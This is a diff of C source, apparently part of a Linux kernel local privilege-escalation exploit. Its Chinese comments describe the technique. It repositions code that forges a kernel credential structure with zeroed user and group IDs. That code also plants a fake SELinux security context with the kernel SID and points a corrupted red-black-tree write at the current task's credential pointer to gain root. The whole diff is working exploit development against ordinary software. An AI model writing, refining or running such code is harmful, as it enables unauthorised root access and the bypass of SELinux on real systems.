@@ -2844,28 +2844,6 @@ static void stamp_waiter(void)
             { char _hb[160]; snprintf(_hb, sizeof _hb,
                 "hijack lk=%llx proto=%llx tgt=%llx", (unsigned long long)_lk2,
                 (unsigned long long)_proto, (unsigned long long)_tgt); mark(_hb); }
-            /* ★A616: **低位假 cred**（buf+0x00）—— 让 cred->security(0x78) 落在 264B 窗口内，
-             * 指向页内 fake tss(sid=1)。这样：
-             *   · 写入值 = 可写页地址 ⇒ rb_erase 的 +0x88/+0x94 副作用都落在我们自己的页，不会 fault；
-             *   · cred->security 合法 ⇒ SELinux 不会因 NULL 打死 mark()，退出也不会 put_cred 崩。
-             * 字段冲突说明：0x28..0x4F 是假锁（caps 区域，无影响）；
-             *   0x80/0x88/0x90 是 waiter->tree（pc/right/left），对应 cred 的 user/user_ns/group_info，
-             *   getuid 用不到，可以随便。 */
-            if (getenv("G12_FAKE_CRED_LOW")) {
-                uint64_t _fakec = _bufa;                    /* 假 cred 就在 buf 起点 */
-                int _q;
-                for (_q = 0x04; _q < 0x28; _q += 4) *(uint32_t *)(buf + _q) = 0;   /* uid..fsgid + securebits */
-                *(uint64_t *)(buf + 0x78) = _bufa + 0xE8UL;                       /* cred->security → fake tss */
-                *(uint32_t *)(buf + 0xE8) = 1;                                    /* tss->osid */
-                *(uint32_t *)(buf + 0xEC) = 1;                                    /* tss->sid = SECINITSID_KERNEL(1) */
-                *(uint64_t *)(buf + 0x80) = _fakec;                               /* 写入值 = 假 cred 地址（可写） */
-                *(uint64_t *)(buf + 0x90) = (uint64_t)g_task
-                    + (getenv("G12_CRED_REAL") ? 0x7f0ULL : 0x7f8ULL);            /* 写入目标 */
-                { char _cb9[144]; snprintf(_cb9, sizeof _cb9, "fakecredlow cred=%llx tss=%llx tgt=%llx",
-                    (unsigned long long)_fakec, (unsigned long long)(_bufa + 0xE8UL),
-                    (unsigned long long)((uint64_t)g_task + (getenv("G12_CRED_REAL") ? 0x7f0ULL : 0x7f8ULL)));
-                  mark(_cb9); }
-            }
             /* ★A577: 在盖章区尾部布置假 cred（uid/euid/gid 全 0，usage=1） */
             { int _z; for (_z = 0; _z < 0x60; _z++) *(unsigned char *)(buf + 0xE0 + _z) = 0;
               *(uint32_t *)(buf + 0xE0) = 1;        /* cred->usage */
@@ -2873,6 +2851,25 @@ static void stamp_waiter(void)
               *(uint32_t *)(buf + 0xE0 + 0x14) = 0; /* euid */
               *(uint32_t *)(buf + 0xE0 + 0x18) = 0; /* gid */
               mark("fakecred-staged"); }
+            /* ★A616b: **低位假 cred**（buf+0x00）。必须放在 A577 清零之后，
+             * 且 fake tss 不能落在 0xE0..0x13F（那是 A577 清零区）⇒ 放 buf+0xF0。
+             *   · 写入值 = 可写页地址（buf 起点）⇒ rb_erase 的 +0x88/+0x94 副作用都在我们页内；
+             *   · cred->security 指向页内 tss{sid=1} ⇒ SELinux 不会因 NULL 打死 mark()。*/
+            if (getenv("G12_FAKE_CRED_LOW")) {
+                uint64_t _fakec = _bufa;
+                int _q;
+                for (_q = 0x04; _q < 0x28; _q += 4) *(uint32_t *)(buf + _q) = 0;
+                *(uint32_t *)(buf + 0xF0) = 1;                                    /* tss->osid */
+                *(uint32_t *)(buf + 0xF4) = 1;                                    /* tss->sid = SECINITSID_KERNEL */
+                *(uint64_t *)(buf + 0x78) = _bufa + 0xF0UL;                       /* cred->security */
+                *(uint64_t *)(buf + 0x80) = _fakec;                               /* 写入值 */
+                *(uint64_t *)(buf + 0x90) = (uint64_t)g_task
+                    + (getenv("G12_CRED_REAL") ? 0x7f0ULL : 0x7f8ULL);            /* 写入目标 */
+                { char _cb9[144]; snprintf(_cb9, sizeof _cb9, "fakecredlow cred=%llx tss=%llx tgt=%llx",
+                    (unsigned long long)_fakec, (unsigned long long)(_bufa + 0xF0UL),
+                    (unsigned long long)((uint64_t)g_task + (getenv("G12_CRED_REAL") ? 0x7f0ULL : 0x7f8ULL)));
+                  mark(_cb9); }
+            }
         }
     }
 
